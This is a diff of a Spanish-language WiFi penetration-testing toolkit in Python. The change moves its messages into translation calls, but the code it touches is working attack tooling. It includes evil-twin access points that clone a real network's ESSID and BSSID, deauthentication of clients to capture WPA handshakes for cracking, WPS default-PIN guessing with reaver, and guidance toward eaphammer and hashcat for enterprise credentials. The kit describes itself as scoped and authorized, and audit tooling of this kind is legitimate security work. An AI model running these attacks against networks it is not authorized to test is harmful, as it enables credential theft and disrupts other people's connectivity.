+        raise ValueError((t('wifi.evil_twin.invalid_duration', '--segundos debe estar entre 10 y 600')))
     if seco:
-        print(f"Plan: AP abierto '{ssid}' canal {canal} por {segundos}s en "
-              f"{interfaz}; se perderá el WiFi durante la prueba y se contarán "
-              "las asociaciones entrantes")
+        print(('Plan: ' + t('wifi.evil_twin.plan', "AP abierto '{value}' canal {detail} por {extra}s en {context}; se perderá el WiFi durante la prueba y se contarán las asociaciones entrantes", value=ssid, detail=canal, extra=segundos, context=interfaz)))
         return 0
     interfaz = _restaurar_si_monitor(interfaz)
     modo = _modo_interfaz(interfaz)
     if modo != "managed":
-        raise ValueError(f"{interfaz} está en modo {modo}; evil-twin usa la "
-                         "interfaz en managed (sin monitor)")
+        raise ValueError((t('wifi.evil_twin.managed_required', '{value} está en modo {detail}; evil-twin usa la interfaz en managed (sin monitor)', value=interfaz, detail=modo)))
     if os.geteuid() != 0:
-        raise ValueError("requiere sudo")
+        raise ValueError((t('wifi.evil_twin.root_required', 'requiere sudo')))
     hostapd = binario("hostapd")
     dnsmasq = binario("dnsmasq")
     hostapd_cli = binario("hostapd_cli")
@@ -1708,9 +1635,8 @@ def evil_twin(interfaz, ssid, canal=1, segundos=60, seco=False):
         leases = (carpeta / "dnsmasq.leases")
         alquilados = (sum(1 for _ in leases.open()) if leases.is_file() else 0)
         for mac in sorted(asociados):
-            print(f"asociado: {mac[:8]}xx:xx:xx:{mac[-5:]}")
-        print(f"Dispositivos que se unieron al clon: {len(asociados)} "
-              f"(DHCP concedido: {alquilados})")
+            print((t('wifi.evil_twin.associated', 'asociado: {value}xx:xx:xx:{detail}', value=mac[:8], detail=mac[-5:])))
+        print((t('wifi.evil_twin.clone_summary', 'Dispositivos que se unieron al clon: {value} (DHCP concedido: {detail})', value=len(asociados), detail=alquilados)))
         return 0 if asociados else 1
     finally:
         for nombre in ("hostapd.pid", "dnsmasq.pid"):
@@ -1735,11 +1661,10 @@ def evil_twin(interfaz, ssid, canal=1, segundos=60, seco=False):
 def enterprise(interfaz, banda="abg", segundos=20, forzar=False, seco=False):
     """Detección de APs 802.1X (AUTH=MGT) y guía para eaphammer."""
     if seco:
-        print(f"Plan: {segundos}s de escaneo y filtrado de APs con AUTH=MGT "
-              f"(empresa) en banda {banda}")
+        print(('Plan: ' + t('wifi.enterprise.plan', '{value}s de escaneo y filtrado de APs con AUTH=MGT (empresa) en banda {detail}', value=segundos, detail=banda)))
         return 0
     if os.geteuid() != 0:
-        raise ValueError("requiere sudo e interfaz en modo monitor")
+        raise ValueError((t('wifi.enterprise.monitor_required', 'requiere sudo e interfaz en modo monitor')))
     airodump = binario("airodump-ng")
     os.umask(0o077)
     carpeta = _carpeta_capturas("mgt_")
@@ -1765,16 +1690,12 @@ def enterprise(interfaz, banda="abg", segundos=20, forzar=False, seco=False):
                     mgt.append((campos[0], campos[3].strip(), campos[13].strip()))
         if mgt:
             for bssid, canal, essid in mgt:
-                print(f"AP 802.1X: {bssid} canal {canal} ESSID '{essid.strip()}'")
-            print("Ataque típico: eaphammer (hostapd-wpe + Evil Twin) para "
-                  "capturar MSCHAPv2 y crackearlo con hashcat -m 5500")
+                print((t('wifi.enterprise.enterprise_ap', "AP 802.1X: {value} canal {detail} ESSID '{extra}'", value=bssid, detail=canal, extra=essid.strip())))
+            print((t('wifi.enterprise.attack_hint', 'Ataque típico: eaphammer (hostapd-wpe + Evil Twin) para capturar MSCHAPv2 y crackearlo con hashcat -m 5500')))
             if not shutil.which("eaphammer"):
-                print("eaphammer no está instalado: git clone https://github.com/"
-                      "securestate/eaphammer && ./eaphammer --cert-wizard "
-                      "(fuera del ámbito acotado del kit)")
+                print((t('wifi.enterprise.missing_tool', 'eaphammer no está instalado: git clone https://github.com/securestate/eaphammer && ./eaphammer --cert-wizard (fuera del ámbito acotado del kit)')))
             return 0
-        print("Sin APs 802.1X (AUTH=MGT) en el barrido: el entorno es SOHO "
-              "personal, el ataque enterprise no aplica")
+        print((t('wifi.enterprise.no_enterprise_aps', 'Sin APs 802.1X (AUTH=MGT) en el barrido: el entorno es SOHO personal, el ataque enterprise no aplica')))
         return 1
     finally:
         _ceder(carpeta)
@@ -1783,17 +1704,16 @@ def enterprise(interfaz, banda="abg", segundos=20, forzar=False, seco=False):
 def krack(seco=False):
     """Comprobación lado cliente: versiones de wpa_supplicant/hostapd vs KRACK y FragAttacks."""
     if seco:
-        print("Plan: leer versiones locales de wpa_supplicant y hostapd y "
-              "compararlas con los parches de KRACK (2.7) y FragAttacks (2.10)")
+        print(('Plan: ' + t('wifi.krack.plan', 'leer versiones locales de wpa_supplicant y hostapd y compararlas con los parches de KRACK (2.7) y FragAttacks (2.10)')))
         return 0
     objetivos = {"wpa_supplicant": ("/usr/sbin/wpa_supplicant", "-v", "2.7",
-                                    "KRACK (2017) se parcheó en 2.7"),
+                                    (t('wifi.krack.supplicant_patch', 'KRACK (2017) se parcheó en 2.7'))),
                  "hostapd": ("/usr/sbin/hostapd", "-v", "2.7",
-                             "KRACK en el AP se parcheó en 2.7")}
+                             (t('wifi.krack.ap_patch', 'KRACK en el AP se parcheó en 2.7')))}
     saneados = 0
     for nombre, (ruta, flag, minimo, nota) in objetivos.items():
         if not Path(ruta).exists():
-            print(f"{nombre}: no instalado — no aplica")
+            print((t('wifi.krack.not_installed', '{value}: no instalado — no aplica', value=nombre)))
             saneados += 1
             continue
         try:
@@ -1801,7 +1721,7 @@ def krack(seco=False):
                                     timeout=10, check=False)
             salida = salida.stdout + salida.stderr  # hostapd -v escribe por stderr
         except OSError:
-            print(f"{nombre}: no se pudo ejecutar — inconcluso")
+            print((t('wifi.krack.execution_failed', '{value}: no se pudo ejecutar — inconcluso', value=nombre)))
             continue
         version = ""
         for token in salida.replace("v", " ").split():
@@ -1812,24 +1732,14 @@ def krack(seco=False):
             actual = tuple(int(x) for x in version.split(".")[:2])
             umbral = tuple(int(x) for x in minimo.split("."))
         except ValueError:
-            print(f"{nombre}: versión ilegible — inconcluso")
+            print((t('wifi.krack.version_unknown', '{value}: versión ilegible — inconcluso', value=nombre)))
             continue
-        estado = "parcheado" if actual >= umbral else "VULNERABLE"
+        estado = (t('wifi.krack.patched', 'parcheado')) if actual >= umbral else "VULNERABLE"
         print(f"{nombre} {version}: {estado} — {nota}")
         if actual >= umbral:
             saneados += 1
-    print("FragAttacks (2021) exige además el kernel y el stack Bluetooth al día: "
-          "mantén las actualizaciones de Debian; la prueba activa (client-attack "
-          "de KRACK, demo_*.py de FragAttacks) ataca a los CLIENTES, no al AP, y "
-          "queda fuera del ámbito acotado del kit")
-    print("IMPORTANTE sobre el objetivo: KRACK se prueba CONTRA el supplicant "
-          "del dispositivo que se conecta. Comprobarte a ti mismo solo dice si "
-          "TU portátil está parcheado (y sí, lo estás: es el emisor y el "
-          "receptor a la vez). Para una prueba activa hay que elegir OTRO "
-          "objetivo: esta máquina emite un AP con hostapd (wifi-evil-twin) y "
-          "el dispositivo elegido (un móvil o tablet antiguos sin parchear) se "
-          "conecta a él; el parche que importa es el del cliente atacado, no "
-          "el del emisor")
+    print((t('wifi.krack.fragattacks_advice', 'FragAttacks (2021) exige además el kernel y el stack Bluetooth al día: mantén las actualizaciones de Debian; la prueba activa (client-attack de KRACK, demo_*.py de FragAttacks) ataca a los CLIENTES, no al AP, y queda fuera del ámbito acotado del kit')))
+    print((t('wifi.krack.target_notice', 'IMPORTANTE sobre el objetivo: KRACK se prueba CONTRA el supplicant del dispositivo que se conecta. Comprobarte a ti mismo solo dice si TU portátil está parcheado (y sí, lo estás: es el emisor y el receptor a la vez). Para una prueba activa hay que elegir OTRO objetivo: esta máquina emite un AP con hostapd (wifi-evil-twin) y el dispositivo elegido (un móvil o tablet antiguos sin parchear) se conecta a él; el parche que importa es el del cliente atacado, no el del emisor')))
     return 0 if saneados == len(objetivos) else 1
 
 
@@ -1838,16 +1748,15 @@ def wps_pins(interfaz, bssid, canal, limite=10, seco=False):
     bssid = validar_objetivo(interfaz, bssid, canal)
     lista = Path(__file__).resolve().parent / "wordlists" / "wps_pins_fabricante.txt"
     if not lista.is_file():
-        raise ValueError(f"falta {lista}")
+        raise ValueError((t('wifi.wps_pins.missing_list', 'falta {value}', value=lista)))
     pines = [linea.strip() for linea in lista.read_text().splitlines()
              if linea.strip() and not linea.startswith("#")]
     limite = max(1, min(int(limite), len(pines)))
     if seco:
-        print(f"Plan: hasta {limite} PINes por defecto ({len(pines)} en el "
-              f"diccionario) contra {bssid}, canal {canal}")
+        print(('Plan: ' + t('wifi.wps_pins.plan', 'hasta {value} PINes por defecto ({detail} en el diccionario) contra {extra}, canal {context}', value=limite, detail=len(pines), extra=bssid, context=canal)))
         return 0
     if os.geteuid() != 0:
-        raise ValueError("requiere sudo e interfaz en modo monitor")
+        raise ValueError((t('wifi.wps_pins.monitor_required', 'requiere sudo e interfaz en modo monitor')))
     reaver = binario("reaver")
     os.umask(0o077)
     carpeta = _carpeta_capturas("wpspins_")
@@ -1867,11 +1776,10 @@ def wps_pins(interfaz, bssid, canal, limite=10, seco=False):
             if proceso is not None and ("PIN Verified" in texto
                                         or "WPS PIN: " in texto
                                         and "successful" in texto):
-                print(f"PIN aceptado: {pin[:2]}**{pin[-2:]} (ver "
-                      f"{carpeta / f'pin_{pin}.log'})")
+                print(((t('wifi.wps_pins.pin_accepted', 'PIN aceptado:') + f" {pin[:2]}**{pin[-2:]} (" + t('wifi.wps_pins.see_report', 'ver') + f" {carpeta / f'pin_{pin}.log'})")))
                 return 0
-            print(f"pin {indice}/{limite}: {pin[:2]}**{pin[-2:]} rechazado")
-        print("Ningún PIN por defecto del diccionario fue aceptado")
+            print(((f"pin {indice}/{limite}: {pin[:2]}**{pin[-2:]} " + t('wifi.wps_pins.pin_rejected', 'rechazado'))))
+        print((t('wifi.wps_pins.no_pin', 'Ningún PIN por defecto del diccionario fue aceptado')))
         return 1
     finally:
         _ceder(carpeta)
@@ -1895,19 +1803,16 @@ def evil_capture(interfaz, ssid, bssid, canal, segundos=90, seco=False):
     """Evil twin capturamanos: clona ESSID+BSSID exactos con WPA2, desautentica
     a los clientes del AP real y captura sus handshakes de reintento."""
     if not ssid:
-        raise ValueError("--ssid es obligatorio (el SSID a clonar)")
+        raise ValueError((t('wifi.evil_capture.missing_ssid', '--ssid es obligatorio (el SSID a clonar)')))
     if not 30 <= segundos <= 300:
-        raise ValueError("--segundos debe estar entre 30 y 300")
+        raise ValueError((t('wifi.evil_capture.invalid_duration', '--segundos debe estar entre 30 y 300')))
     if seco:
-        print(f"Plan: clonar '{ssid}' ({bssid}, canal {canal}) con WPA2-PSK "
-              f"dummy en {interfaz}, desautenticar clientes y capturar "
-              f"handshakes de reintento durante {segundos}s")
+        print(('Plan: ' + t('wifi.evil_capture.plan', "clonar '{value}' ({detail}, canal {extra}) con WPA2-PSK dummy en {context}, desautenticar clientes y capturar handshakes de reintento durante {item}s", value=ssid, detail=bssid, extra=canal, context=interfaz, item=segundos)))
         return 0
     interfaz = _restaurar_si_monitor(interfaz)
     bssid = validar_objetivo(interfaz, bssid, canal)
     if os.geteuid() != 0:
-        raise ValueError("requiere sudo; la interfaz debe estar en managed "
-                         "(sin monitor) y con NetworkManager suelto")
+        raise ValueError((t('wifi.evil_capture.managed_required', 'requiere sudo; la interfaz debe estar en managed (sin monitor) y con NetworkManager suelto')))
     hostapd = binario("hostapd")
     airodump = binario("airodump-ng")
     aireplay = binario("aireplay-ng")
@@ -1915,7 +1820,7 @@ def evil_capture(interfaz, ssid, bssid, canal, segundos=90, seco=False):
     iw = binario("iw")
     phy = Path(f"/sys/class/net/{interfaz}/phy80211")
     if not phy.exists():
-        raise ValueError(f"{interfaz} no tiene phy80211")
+        raise ValueError((t('wifi.evil_capture.missing_phy', '{value} no tiene phy80211', value=interfaz)))
     phy = phy.readlink().name if hasattr(phy, "readlink") else os.readlink(phy).split("/")[-1]
     os.umask(0o077)
     carpeta = _carpeta_capturas("evilcap_")
@@ -1951,16 +1856,14 @@ def evil_capture(interfaz, ssid, bssid, canal, segundos=90, seco=False):
                 stdout=errf, stderr=errf, timeout=30, check=False)
             if arranque.returncode != 0:
                 errf.seek(0)
-                raise ValueError("hostapd no pudo levantar el clon: "
+                raise ValueError((t('wifi.evil_capture.clone_failed', 'hostapd no pudo levantar el clon:') + ' ')
                                  + errf.read().strip()[-300:])
         with open(os.devnull, "wb") as nada:
             creacion = subprocess.run(
                 [iw, "phy", phy, "interface", "add", vif, "type", "monitor"],
                 stdout=nada, stderr=nada, timeout=15, check=False)
         if creacion.returncode != 0:
-            raise ValueError("el chip no permite AP+monitor simultáneos "
-                             "(iw interface add falló): en mt7925 prueba "
-                             "otro canal o reinicia el driver mt7925e")
+            raise ValueError((t('wifi.evil_capture.concurrent_mode_unsupported', 'el chip no permite AP+monitor simultáneos (iw interface add falló): en mt7925 prueba otro canal o reinicia el driver mt7925e')))
         with open(os.devnull, "wb") as nada:
             subprocess.run(["ip", "link", "set", vif, "up"], stdout=nada,
                            stderr=nada, timeout=10, check=False)
@@ -1976,13 +1879,10 @@ def evil_capture(interfaz, ssid, bssid, canal, segundos=90, seco=False):
             # asociado y visible en el CSV no va a reconectarse nunca
             clientes = _clientes_del_csv(str(cap) + "-01.csv", bssid)
             if clientes:
-                print(f"clientes asociados al AP real: {len(clientes)}: "
+                print((t('wifi.evil_capture.associated_clients', 'clientes asociados al AP real: {count}:', count=len(clientes)) + " ")
                       + ", ".join(sorted(clientes)))
             else:
-                print("AVISO: 0 clientes asociados tras 12 s de airodump en "
-                      "el canal: el deauth no capturará handshakes si nadie "
-                      "estaba conectado. Conecta un dispositivo al SSID real "
-                      "y repite la prueba")
+                print((t('wifi.evil_capture.no_clients_warning', 'AVISO: 0 clientes asociados tras 12 s de airodump en el canal: el deauth no capturará handshakes si nadie estaba conectado. Conecta un dispositivo al SSID real y repite la prueba')))
             with open(os.devnull, "wb") as nada:
                 if clientes:
                     # deauth dirigido por cliente: el broadcast lo traga el
@@ -2014,14 +1914,12 @@ def evil_capture(interfaz, ssid, bssid, canal, segundos=90, seco=False):
                                check=False)
             if hash_22000.is_file():
                 lineas = sum(1 for _ in hash_22000.open())
-        print(f"clientes vistos del AP real: {len(clientes)}; "
-              f"handshakes capturados: {lineas}")
+        print((t('wifi.evil_capture.capture_summary', 'clientes vistos del AP real: {value}; handshakes capturados: {detail}', value=len(clientes), detail=lineas)))
         if lineas:
             print(f"ARTEFACTO={hash_22000}")
-            print(f"Crackéalo con: auditor_generico.sh --tipo wifi {hash_22000}")
+            print((t('wifi.evil_capture.crack_hint', 'Crackéalo con: auditor_generico.sh --tipo wifi {value}', value=hash_22000)))
         else:
-            print("Sin handshakes: los clientes no reintentaron contra el clon "
-                  "(señal débil o PMF activo en el AP real)")
+            print((t('wifi.evil_capture.no_handshakes', 'Sin handshakes: los clientes no reintentaron contra el clon (señal débil o PMF activo en el AP real)')))
         return 0 if lineas else 1
     finally:
         pid = carpeta / "hostapd.pid"
@@ -2055,7 +1953,7 @@ def evil_capture(interfaz, ssid, bssid, canal, segundos=90, seco=False):
 
 
 def main():
-    parser = argparse.ArgumentParser(description=__doc__)
+    parser = argparse.ArgumentParser(description=t('wifi.main.description', 'Pruebas WiFi acotadas: bloqueo WPS PIN y adquisición PMKID autorizada.'))
     sub = parser.add_subparsers(dest="accion", required=True)
     for accion in ("wifi-wps-pin", "wifi-pmkid"):
         subparser = sub.add_parser(accion)
@@ -2066,7 +1964,7 @@ def main():
         if accion == "wifi-wps-pin":
             subparser.add_argument("--limite-intentos", type=int, default=3)
             subparser.add_argument("--pixie", action="store_true",
-                                   help="Pixie Dust: crack offline del PIN sin fuerza bruta")
+                                   help=(t('wifi.main.pixie_help', 'Pixie Dust: crack offline del PIN sin fuerza bruta')))
         else:
             subparser.add_argument("--banda", choices=("2g", "5g"))
             subparser.add_argument("--segundos", type=int, default=30)
@@ -2084,8 +1982,7 @@ def main():
     scan_parser.add_argument("--dry-run", action="store_true")
     escanear_parser = sub.add_parser("wifi-escanear")
     escanear_parser.add_argument("--guardar-en",
-                                 help="ruta donde volcar la lista parcial "
-                                      "cada 10 s y al interrumpir")
+                                 help=(t('wifi.main.partial_list_help', 'ruta donde volcar la lista parcial cada 10 s y al interrumpir')))
     escanear_parser.add_argument("--interfaz", required=True)
     escanear_parser.add_argument("--banda", choices=("bg", "a", "abg"), default="abg")
     escanear_parser.add_argument("--segundos", type=int, default=20)
@@ -2145,24 +2042,22 @@ def main():
     reset_parser = sub.add_parser("wifi-reset")
     reset_parser.add_argument("--interfaz")
     reset_parser.add_argument("--con-driver", action="store_true",
-                              help="además del down/up, rebind completo del "
-                                   "driver PCI (tarjeta colgada)")
+                              help=(t('wifi.main.rebind_help', 'además del down/up, rebind completo del driver PCI (tarjeta colgada)')))
     reset_parser.add_argument("--dry-run", action="store_true")
     connect_parser = sub.add_parser("wifi-conectar")
     connect_parser.add_argument("--ssid", required=True)
     connect_parser.add_argument("--pass", dest="clave",
-                                help="sin eco en terminal si se omite")
+                                help=(t('wifi.main.password_help', 'sin eco en terminal si se omite')))
     connect_parser.add_argument("--interfaz")
     connect_parser.add_argument("--script",
-                                help="ruta del guion .sh de reconexión "
-                                     "(por defecto ~/wifi-<ssid>.sh)")
+                                help=(t('wifi.main.script_help', 'ruta del guion .sh de reconexión (por defecto ~/wifi-<ssid>.sh)')))
     connect_parser.add_argument("--espera", type=int, default=25)
     connect_parser.add_argument("--dry-run", action="store_true")
     mac_parser = sub.add_parser("wifi-mac")
     mac_parser.add_argument("--interfaz")
-    mac_parser.add_argument("--mac", help="AA:BB:CC:DD:EE:FF o 'random'")
+    mac_parser.add_argument("--mac", help=(t('wifi.main.mac_help', "AA:BB:CC:DD:EE:FF o 'random'")))
     mac_parser.add_argument("--restaurar", action="store_true",
-                            help="devolver la MAC permanente de fábrica")
+                            help=(t('wifi.main.restore_help', 'devolver la MAC permanente de fábrica')))
     mac_parser.add_argument("--dry-run", action="store_true")
     args = parser.parse_args()
     try:
@@ -2211,7 +2106,7 @@ def main():
             if args.listar:
                 return listar_interfaces_wifi()
             if not args.interfaz or not args.accion_monitor:
-                parser.error("wifi-monitor requiere --listar, o --interfaz y --accion")
+                parser.error((t('wifi.main.missing_monitor_action', 'wifi-monitor requiere --listar, o --interfaz y --accion')))
             return wifi_monitor(args.interfaz, args.accion_monitor, args.forzar, args.dry_run)
         return pmkid(args.interfaz, args.bssid, args.canal, args.banda,
                      args.segundos, args.salida, args.dry_run)
